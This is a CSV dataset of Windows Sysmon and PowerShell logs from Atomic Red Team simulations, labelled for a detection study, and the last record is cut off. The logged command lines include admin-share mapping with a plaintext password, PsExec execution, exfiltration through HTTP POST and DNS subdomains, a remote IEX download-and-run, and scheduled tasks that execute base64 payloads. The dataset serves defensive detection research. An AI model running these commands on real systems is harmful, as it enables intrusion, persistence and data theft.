@@ -1,0 +1,1752 @@
+﻿annotation_id,technique,scenario,log,annotation_source,record_id,code,channel,host,provider,displayed_time,message,event_uid,evtx_timestamp,evtx_source,score,detected
+T1021_002_malicious_logs(GT).txt:1,T1021.002,Atomic Test #1 - Map admin share,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1021_002_malicious_logs(GT).txt,394917,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 02:52:09 PM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-03 06:52:09.460
+ProcessGuid: {6f6dba56-b219-66d6-793b-2b0000001700}
+ProcessId: 4124
+Image: C:\Windows\System32\net.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Net Command
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: net.exe
+CommandLine: net  use \\Target\C$ P@ssw0rd1 /u:DOMAIN\Administrator
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=88B101598CC6726B7A57D02B1FA95BE1B272A821,MD5=0BD94A338EEA5A4E1F2830AE326E6D19,SHA256=9F376759BCBCD705F726460FC4A7E2B07F310F52BAA73CAAAAA124FDDBDF993E,IMPHASH=57F0C47AE2A1A2C06C8B987372AB0B07
+ParentProcessGuid: {6f6dba56-b219-66d6-783b-2b0000001700}
+ParentProcessId: 3816
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd.exe  /c ""net use \\Target\C$ P@ssw0rd1 /u:DOMAIN\Administrator""
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1021.002\T1021_002.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",cc7b7588f88e6ab817225fa8f0feffb3c4b55ab8327fe74d641be5a5c79bb907,2024-09-03T06:52:09.4610782Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1021.002\T1021_002.evtx,0.3629455,False
+T1021_002_malicious_logs(GT).txt:2,T1021.002,Atomic Test #1 - Map admin share,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1021_002_malicious_logs(GT).txt,394897,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 02:52:09 PM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-03 06:52:09.436
+ProcessGuid: {6f6dba56-b219-66d6-783b-2b0000001700}
+ProcessId: 3816
+Image: C:\Windows\System32\cmd.exe
+FileVersion: 10.0.19041.4355 (WinBuild.160101.0800)
+Description: Windows Command Processor
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: Cmd.Exe
+CommandLine: cmd.exe  /c ""net use \\Target\C$ P@ssw0rd1 /u:DOMAIN\Administrator""
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=DF79C86FDD11B9CCB89148458E509F879C72566C,MD5=2B40C98ED0F7A1D3B091A3E8353132DC,SHA256=BADF4752413CB0CBDC03FB95820CA167F0CDC63B597CCDB5EF43111180E088B0,IMPHASH=272245E2988E1E430500B852C4FB5E18
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1021.002\T1021_002.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",422c68a30cb34dfce29fe0cc013f6ee3a4de5e14c7cb6ae2a97b016a6ce4b25f,2024-09-03T06:52:09.4409160Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1021.002\T1021_002.evtx,0.3629455,False
+T1021_002_malicious_logs(GT).txt:4,T1021.002,Atomic Test #2 - Map Admin Share PowerShell,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1021_002_malicious_logs(GT).txt,3034,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:13:48 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+New-PSDrive -name g -psprovider filesystem -root \\Target\C$
+
+ScriptBlock ID: 9e385d2d-2683-4f6a-a714-96d652a24e65
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1021.002\T1021_002_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",f87de18eb6026e524c935940f9af4ebeec82a5fcb236b8da39659772ece303bf,2024-10-02T03:13:48.8062718Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1021.002\T1021_002_powershell.evtx,0.3658341,True
+T1021_002_malicious_logs(GT).txt:6,T1021.002,Atomic Test #3 - Copy and Execute File with PsExec,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1021_002_malicious_logs(GT).txt,399314,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 02:52:56 PM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-03 06:52:56.156
+ProcessGuid: {6f6dba56-b248-66d6-ce3b-2b0000001700}
+ProcessId: 104932
+Image: E:\PsExec.exe
+FileVersion: 2.43
+Description: Execute processes remotely
+Product: Sysinternals PsExec
+Company: Sysinternals - www.sysinternals.com
+OriginalFileName: psexec.c
+CommandLine: ""E:/PsExec.exe""  \\localhost -accepteula -c C:\Windows\System32\cmd.exe
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=3E2272B916DA4BE3C120D17490423230AB62C174,MD5=24A648A48741B1AC809E47B9543C6F12,SHA256=078163D5C16F64CAA5A14784323FD51451B8C831C73396B967B4E35E6879937B,IMPHASH=1193BC223DAD681F22F8248608CBB592
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1021.002\T1021_002.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",5b7b27e10e17141ec9b0a4948f9e349311a9a904104a3ed2857c5ef47012e853,2024-09-03T06:52:56.1617859Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1021.002\T1021_002.evtx,0.36583754,True
+T1021_002_malicious_logs(GT).txt:8,T1021.002,Atomic Test #4 - Execute command writing output to local Admin Share,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1021_002_malicious_logs(GT).txt,401116,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 02:53:14 PM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-03 06:53:14.311
+ProcessGuid: {6f6dba56-b25a-66d6-ea3b-2b0000001700}
+ProcessId: 12100
+Image: C:\Windows\System32\cmd.exe
+FileVersion: 10.0.19041.4355 (WinBuild.160101.0800)
+Description: Windows Command Processor
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: Cmd.Exe
+CommandLine: cmd.exe  /Q /c hostname 
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=DF79C86FDD11B9CCB89148458E509F879C72566C,MD5=2B40C98ED0F7A1D3B091A3E8353132DC,SHA256=BADF4752413CB0CBDC03FB95820CA167F0CDC63B597CCDB5EF43111180E088B0,IMPHASH=272245E2988E1E430500B852C4FB5E18
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1021.002\T1021_002.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",589b10dae87d40392199c1fbefd399fb54f1770678751d04239da65efeb0c690,2024-09-03T06:53:14.3139219Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1021.002\T1021_002.evtx,0.3629455,False
+T1041_malicious_logs(GT).txt:1,T1041,Atomic Test #1 - C2 Data Exfiltration,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1041_malicious_logs(GT).txt,3342,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:41:10 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-WebRequest -Uri example.com -Method POST -Body $filecontent -DisableKeepAlive
+
+ScriptBlock ID: b222da0b-b43d-4c01-bd6f-5092e40a94ad
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1041\T1041_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",3fc12f7d8bb16934db5e6484735b7e6b3f4b245485686975d59d6c572fb2cf41,2024-10-02T03:41:10.9738208Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1041\T1041_powershell.evtx,0.3658341,True
+T1041_malicious_logs(GT).txt:2,T1041,Atomic Test #1 - C2 Data Exfiltration,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1041_malicious_logs(GT).txt,3336,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:41:10 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+if(-not (Test-Path $env:TEMP\LineNumbers.txt)){ 
+  1..100 | ForEach-Object { Add-Content -Path $env:TEMP\LineNumbers.txt -Value ""This is line $_."" }
+}
+
+ScriptBlock ID: c6124253-3ddb-4605-a591-1c1ac7a9b3b4
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1041\T1041_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",929924c3aa9bccbebe41fe154ad5171a9d6e77581178baa24920fcdfb514c202,2024-10-02T03:41:10.9300545Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1041\T1041_powershell.evtx,0.3658341,True
+T1041_malicious_logs(GT).txt:4,T1041,Atomic Test #2 - Text Based Data Exfiltration using DNS subdomains,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1041_malicious_logs(GT).txt,3366,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:42:08 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+foreach ($chunk in $chunks) {
+    $dnsQuery = $chunk + ""."" + $dnsServer
+    Resolve-DnsName -Name $dnsQuery
+    Start-Sleep -Seconds 5
+}
+
+ScriptBlock ID: 66ec5254-c6e0-49d6-8a8b-5c20f9d23805
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1041\T1041_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",131e0206b75305fc04523588f30ffacfa058eebcbff9a01d0a855ab213e35d1b,2024-10-02T03:42:08.2004367Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1041\T1041_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:3,T1053.005,Atomic Test #3 - Scheduled task Remote,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,413392,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:41:19 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:41:19.635
+ProcessGuid: {6f6dba56-c8cf-66d7-e71c-2d0000001700}
+ProcessId: 110524
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: SCHTASKS  /Delete /S localhost /U DOMAIN\user /P At0micStrong /TN ""Atomic task"" /F 
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=FCE60EBC7EBCC8B09D5821338391D800E7B37591,MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",d1fbed538b6ce5c2b13c8e6c74bec1b4f45cebc3913d1546ff7edcd42ba34833,2024-09-04T02:41:19.6458752Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:5,T1053.005,Atomic Test #4 - Powershell Cmdlet Scheduled Task,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3036,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:25:42 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+$Action = New-ScheduledTaskAction -Execute ""calc.exe""
+
+ScriptBlock ID: 6fe75adb-a653-4cc2-ac8c-2e5db66a034b
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",ac85f4e440b095fbc29b97d8fa5b6f10ddc4fafa347534c2d4adb361187737f7,2024-10-02T03:25:42.7235241Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:6,T1053.005,Atomic Test #4 - Powershell Cmdlet Scheduled Task,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3075,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:25:45 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Register-ScheduledTask AtomicTask -InputObject $object
+
+ScriptBlock ID: 0b43e2bb-0f44-4f30-8896-b111d803d92a
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",d1142d588a9402fde4dfe2821ca8af632701b532c779af84a42774d9df878a76,2024-10-02T03:25:45.4823700Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:8,T1053.005,Atomic Test #5 - Task Scheduler via VBA,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3087,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:26:28 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+IEX (iwr ""https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1"" -UseBasicParsing) 
+
+ScriptBlock ID: 00786770-4bf7-4d7a-a511-fe104d8ba674
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",56d70d10fadbe8de26dba88d0577ac38259c4fa308f55e5b0ed20e4827e0826e,2024-10-02T03:26:28.3141139Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:9,T1053.005,Atomic Test #5 - Task Scheduler via VBA,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3090,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:26:28 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-MalDoc -macroFile ""E:\T1053.005-macrocode.txt"" -officeProduct ""Word"" -sub ""Scheduler""
+
+ScriptBlock ID: daf1ef98-3c4c-4d47-aada-9dc98e49e98c
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",34f4c9fd69fc4354095fba1c9ebabb4ed1ddd204d20024e1f45e66230f593fed,2024-10-02T03:26:28.7432155Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:11,T1053.005,Atomic Test #6 - WMI Invoke-CimMethod Scheduled Task,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3096,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:27:37 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-CimMethod -ClassName PS_ScheduledTask -NameSpace ""Root\Microsoft\Windows\TaskScheduler"" -MethodName ""RegisterByXml"" -Arguments @{ Force = $true; Xml =$xml; }
+
+ScriptBlock ID: b2143558-3282-4308-b61d-33809a56d77c
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",716c4b2378f748ac58c9dc7049e13967678cd6fecb23c019acf87231cd7dce9b,2024-10-02T03:27:37.5041996Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:13,T1053.005,Atomic Test #7 - Scheduled Task Executing Base64 Encoded Commands From Registry,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,453747,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:47:51 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:47:51.961
+ProcessGuid: {6f6dba56-ca57-66d7-a11f-2d0000001700}
+ProcessId: 75764
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: ""C:\Windows\system32\schtasks.exe"" /Create /F /TN ATOMIC-T1053.005 /TR ""cmd /c start /min '' powershell.exe -Command \""IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\SOFTWARE\\ATOMIC-T1053.005).test)))\"""" /sc daily /st 07:45
+CurrentDirectory: E:\Experiment\Windows-Hacker-Attack-Program\caldera\T1053.005-Scheduled-Task\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=FCE60EBC7EBCC8B09D5821338391D800E7B37591,MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05
+ParentProcessGuid: {6f6dba56-c92c-66d7-881d-2d0000001700}
+ParentProcessId: 10628
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",5b37c455f5ef13ef889f247e85cce104afc9518b1ecf5d3076e0721fe9255a9f,2024-09-04T02:47:51.9669640Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:14,T1053.005,Atomic Test #7 - Scheduled Task Executing Base64 Encoded Commands From Registry,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,444538,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:46:25 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:46:25.989
+ProcessGuid: {6f6dba56-ca01-66d7-071f-2d0000001700}
+ProcessId: 106168
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: schtasks.exe  /Create /F /TN ""ATOMIC-T1053.005"" /TR ""cmd /c start /min '' powershell.exe -Command \`""IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\SOFTWARE\\ATOMIC-T1053.005).test)))\`"""" /sc daily /st 15:15
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=FCE60EBC7EBCC8B09D5821338391D800E7B37591,MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",d0d8003f85db7de101728cbb54a523d885a7346a09d3e4ca4ed7e6501b746e5b,2024-09-04T02:46:25.9957706Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:15,T1053.005,Atomic Test #7 - Scheduled Task Executing Base64 Encoded Commands From Registry,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,442712,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:46:03 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:46:03.484
+ProcessGuid: {6f6dba56-c9eb-66d7-e51e-2d0000001700}
+ProcessId: 107804
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: schtasks.exe  /Create /F /TN ""ATOMIC-T1053.005"" /TR ""cmd /c start /min '' powershell.exe -Command \`""IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\SOFTWARE\\ATOMIC-T1053.005).test)))\`"""" /sc daily /st 15:15
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=FCE60EBC7EBCC8B09D5821338391D800E7B37591,MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05
